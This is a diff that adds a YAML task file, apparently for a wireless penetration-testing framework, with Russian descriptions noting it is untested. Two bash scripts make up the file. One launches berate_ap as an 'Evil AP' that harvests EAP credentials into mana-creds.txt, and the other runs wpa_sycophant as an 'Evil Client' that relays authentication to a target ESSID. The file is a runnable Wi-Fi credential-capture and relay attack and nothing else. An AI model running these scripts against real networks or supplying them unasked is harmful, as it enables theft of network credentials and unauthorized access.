@@ -1,0 +1,53 @@
+description: Relay. Пока не тестил
+
+arguments:
+  essid:
+    description: essid целевой сети
+    replacer: '#essid#'
+  ap-wlan:
+    description: имя интерфейса wlan для AP
+    replacer: '#ap-wlan#'
+  cl-wlan:
+    description: имя интерфейса wlan для клиента
+    replacer: '#cl-wlan#' 
+
+mode:
+  format:
+    ap-wlan: '{!r}'
+    cl-wlan: '{!r}'
+    essid: '{!r}'
+
+file_1:
+  path: config/wpa_sycophant_example.conf
+  replacer: >-
+    #conf#
+  description: 
+
+shell: bash
+item_1:
+  description: запуск berate_ap (Evil AP)
+  script: |-
+    output='./mana-creds.txt';
+    apwlan=#ap-wlan#;
+    ssid=#essid#;
+    sudo nmcli dev set $apwlan managed no; sleep 1;
+    sudo ip link set $apwlan down;
+    sudo iw $apwlan set type managed; 
+    sudo ip link set $apwlan up;
+    sudo berate_ap -n --eap --mana-wpe --wpa-sycophant --mana-credout $output $apwlan $ssid
+
+item_2:
+  description: запуск wpa_sycophant (Evil Client)
+  script: |-
+    ssid=#essid#;
+    clientwlan=#cl-wlan#;
+    apwlan=#ap-wlan#;
+    bssid=$(iw dev $apwlan info | awk '/addr/{print $2}');
+    cp #conf# ./wpa_sycophant.conf;
+    sed -i "s/__SSID__/${ssid}/g" ./wpa_sycophant.conf;
+    sed -i "s/__BSSID__/${bssid}/g" ./wpa_sycophant.conf;
+    sudo nmcli dev set $clientwlan managed no; sleep 1;
+    sudo ip link set $clientwlan down;
+    sudo iw $clientwlan set type managed; 
+    sudo ip link set $clientwlan up;
+    sudo wpa_sycophant -c ./wpa_sycophant.conf -i $clientwlan
